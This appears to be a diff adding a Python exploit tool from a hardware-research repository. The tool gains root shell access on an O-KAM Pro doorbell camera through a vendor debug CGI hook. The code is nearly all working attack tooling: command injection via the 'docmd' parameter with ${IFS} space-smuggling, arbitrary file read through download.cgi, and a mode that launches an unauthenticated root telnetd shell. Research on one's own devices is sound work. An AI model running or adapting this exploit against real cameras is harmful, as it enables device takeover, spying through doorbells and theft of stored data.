@@ -1,0 +1,266 @@
+#!/usr/bin/env python3
+"""okam-root — run commands as root on the O-KAM Pro doorbell over P2P.
+
+The camera ships a vendor debug hook in its CGI bus:
+
+    trans_cmd_string.cgi?cmd=4000&command=1&docmd=<shell command>&
+
+`docmd` is copied into a 128-byte buffer and handed to
+`vfork()/execlp("/bin/sh","sh","-c",...)` inside `encoder`, which rcS starts as
+uid 0.  Nothing is flashed and nothing persists: the rootfs is the kernel's
+initramfs, so every change lives in RAM until the next boot.
+
+Full write-up, evidence and open questions: docs/CGI_DOCMD_ROOT_RCE.md
+
+Usage
+-----
+    okam-root run "<shell command>"      # execute, then pull the output back
+    okam-root exec "<shell command>"     # execute only (no read-back)
+    okam-root read <remote-path> [out]   # download.cgi: read any file
+    okam-root shell [port]               # start telnetd -l /bin/sh on <port>
+    okam-root exec-file <file>           # run a local script line by line
+
+Credentials come from tools/okam_creds.py (env OKAM_* or
+research/private/okam_cloud_photos.conf); the camera's P2P password is read
+from research/analysis/.okam_test_creds.json, the same file live_probe.py uses.
+Nothing secret is printed.
+
+The doorbell is a battery device: every operation may need a wake and a few
+retries.  `run`/`read` are limited by an unstable camera-side file path; see
+docs/CGI_DOCMD_ROOT_RCE.md §4.2 and §6.
+"""
+from __future__ import annotations
+
+import asyncio
+import json
+import os
+import struct
+import sys
+import time
+
+HERE = os.path.dirname(os.path.abspath(__file__))
+REPO = os.path.dirname(HERE)
+BRIDGE = os.path.join(REPO, "research", "reference", "okam-ha-native", "src")
+sys.path.insert(0, BRIDGE)
+sys.path.insert(0, HERE)
+
+from lib.wake_credentials import lazy_wake_credentials  # noqa: E402
+from okam_native.cs2 import (  # noqa: E402
+    CS2Session,
+    CS2Timeout,
+    authenticate_camera,
+    make_cgi_request,
+    read_command,
+    write_command,
+)
+from okam_native.p2p import get_service_parameter, resolve_client_id  # noqa: E402
+from okam_native.wakeup import wake_camera  # noqa: E402
+
+CREDS = os.path.join(REPO, "research", "analysis", ".okam_test_creds.json")
+WAKE = lazy_wake_credentials()
+DOCMD_MAX = 128          # camera-side buffer for the docmd parameter
+OUTFILE = "/tmp/.okam_out"
+
+
+def log(msg: str) -> None:
+    print(f"[{time.strftime('%H:%M:%S')}] {msg}", flush=True)
+
+
+def ifs(command: str) -> str:
+    """Replace literal spaces with ${IFS}.
+
+    A raw space does not survive the camera's CGI query parser intact: the
+    request line is split on whitespace, so `telnetd -l /bin/sh -p 2000`
+    arrives truncated and the argument tail silently disappears.  `${IFS}`
+    expands to the shell's default separators inside `sh -c` and passes the
+    parser untouched.  Verified on hardware 2026-09-25.
+    """
+    return command.replace(" ", "${IFS}")
+
+
+def load_creds() -> tuple[str, str]:
+    with open(CREDS) as fh:
+        creds = json.load(fh)
+    return creds["uid"], creds["pwd"]
+
+
+def wake(did: str) -> None:
+    result = asyncio.run(wake_camera(did, WAKE, timeout=12.0))
+    log(f"wake: requested={result.requested} states={result.states}")
+
+
+def open_session(virtual_uid: str, password: str):
+    transport_uid = resolve_client_id(virtual_uid)
+    log("resolving transport id…")
+    service = get_service_parameter(transport_uid)
+    session = CS2Session(transport_uid, service, prefer_relay=False)
+    last: Exception | None = None
+    for attempt in range(1, 5):
+        log(f"connecting (CS2 UDP) attempt {attempt}/4…")
+        try:
+            session.connect(timeout=55.0)
+            log(f"connected via {session.connect_path}")
+            return session
+        except Exception as error:  # noqa: BLE001
+            last = error
+            log(f"connect attempt {attempt} failed: {error}")
+            session.close()
+            session = CS2Session(transport_uid, service, prefer_relay=False)
+            time.sleep(15)
+    raise RuntimeError(f"P2P session never established: {last}")
+
+
+def connect():
+    vuid, password = load_creds()
+    wake(vuid)
+    session = open_session(vuid, password)
+    login = authenticate_camera(session, password)
+    log(f"authenticated (candidate={login.candidate})")
+    return session, login
+
+
+def send_cgi(cgi: str, tries: int = 4) -> bool:
+    for attempt in range(1, tries + 1):
+        try:
+            session, login = connect()
+            write_command(session, make_cgi_request(cgi, login.user, login.password))
+            command, payload = read_command(session, timeout=10.0)
+            session.close()
+            log(f"cgi ack: 0x{command:04x} {payload[:70]!r}")
+            return True
+        except Exception as error:  # noqa: BLE001
+            log(f"attempt {attempt}/{tries}: {error.__class__.__name__}: {error}")
+            time.sleep(10)
+    return False
+
+
+def docmd(command: str, tries: int = 4) -> bool:
+    wire = ifs(command)
+    if len(wire) > DOCMD_MAX - 8:
+        log(f"warning: encoded command is {len(wire)} bytes; the camera buffer is "
+            f"{DOCMD_MAX} (truncation likely)")
+    cgi = f"trans_cmd_string.cgi?cmd=4000&command=1&docmd={wire}&"
+    log(f"docmd: {command}")
+    return send_cgi(cgi, tries=tries)
+
+
+def fetch(path: str, tries: int = 5, wait: float = 30.0) -> bytes | None:
+    """download.cgi — arbitrary file read.  Camera-side flaky: retries built in."""
+    for attempt in range(1, tries + 1):
+        try:
+            session, login = connect()
+            cgi = f"download.cgi?path={path}&offset=0&"
+            write_command(session, make_cgi_request(cgi, login.user, login.password))
+            command, payload = read_command(session, timeout=10.0)
+            log(f"fetch attempt {attempt}: ack 0x{command:04x} {payload[:40]!r}")
+            data = bytearray()
+            deadline = time.monotonic() + 70.0
+            channel, header = None, b""
+            while time.monotonic() < deadline and channel is None:
+                for ch in range(8):
+                    try:
+                        probe = session.read_exact(ch, 4, timeout=0.5)
+                        if probe[:2] in (b"\xbb\x55", b"\xaa\x55"):
+                            log(f"stream magic on channel {ch}")
+                            channel, header = ch, probe
+                            break
+                    except CS2Timeout:
+                        continue
+            if channel is None:
+                session.close()
+                log(f"fetch attempt {attempt}: no stream; sleeping {wait:.0f}s")
+                time.sleep(wait)
+                continue
+            while time.monotonic() < deadline:
+                remaining = deadline - time.monotonic()
+                try:
+                    if len(header) < 0x20:
+                        header += session.read_exact(channel, 0x20 - len(header),
+                                                     timeout=min(3.0, remaining))
+                        if len(header) < 0x20:
+                            continue
+                    magic, total = struct.unpack("<II", header[:8])
+                    index, field_len = struct.unpack("<II", header[12:20])
+                    if magic == 0x55BB55BB:
+                        session.read_exact(channel, field_len, timeout=min(3.0, remaining))
+                        header = b""
+                        continue
+                    if magic == 0x55AA55AA:
+                        data += session.read_exact(channel, field_len,
+                                                   timeout=min(3.0, remaining))
+                        if total and index + 1 >= total:
+                            session.close()
+                            log(f"fetched {len(data)} bytes")
+                            return bytes(data)
+                        header = b""
+                        continue
+                    header = header[1:]
+                except CS2Timeout:
+                    continue
+            session.close()
+        except Exception as error:  # noqa: BLE001
+            log(f"fetch attempt {attempt}: {error.__class__.__name__}: {error}")
+            time.sleep(wait)
+    return None
+
+
+def usage() -> int:
+    print(__doc__.strip().split("Usage\n-----\n", 1)[-1])
+    return 2
+
+
+def main(argv: list[str]) -> int:
+    if len(argv) < 2:
+        return usage()
+    mode = argv[1]
+
+    if mode == "exec" and len(argv) > 2:
+        return 0 if docmd(argv[2]) else 1
+
+    if mode == "run" and len(argv) > 2:
+        command = argv[2]
+        probe = f"{command} > {OUTFILE} 2>&1"
+        if not docmd(probe):
+            return 1
+        time.sleep(2)
+        data = fetch(OUTFILE)
+        if data is None:
+            log("command was delivered, but the output could not be read back "
+                "(see docs/CGI_DOCMD_ROOT_RCE.md §4.2)")
+            return 3
+        sys.stdout.write(data.decode("utf-8", "replace"))
+        return 0
+
+    if mode == "read" and len(argv) > 2:
+        data = fetch(argv[2])
+        if data is None:
+            return 3
+        if len(argv) > 3:
+            with open(argv[3], "wb") as fh:
+                fh.write(data)
+            log(f"saved {len(data)} bytes -> {argv[3]}")
+        else:
+            sys.stdout.write(data.decode("utf-8", "replace"))
+        return 0
+
+    if mode == "shell":
+        port = argv[2] if len(argv) > 2 else "2000"
+        # -l /bin/sh: no login, direct root shell on the pty
+        return 0 if docmd(f"telnetd -l /bin/sh -p {port}", tries=3) else 1
+
+    if mode == "exec-file" and len(argv) > 2:
+        rc = 0
+        with open(argv[2], encoding="utf-8") as fh:
+            for line in fh:
+                line = line.rstrip("\n")
+                if not line or line.startswith("#"):
+                    continue
+                if not docmd(line):
+                    rc = 1
+        return rc
+
+    return usage()
+
+
+if __name__ == "__main__":
+    raise SystemExit(main(sys.argv))
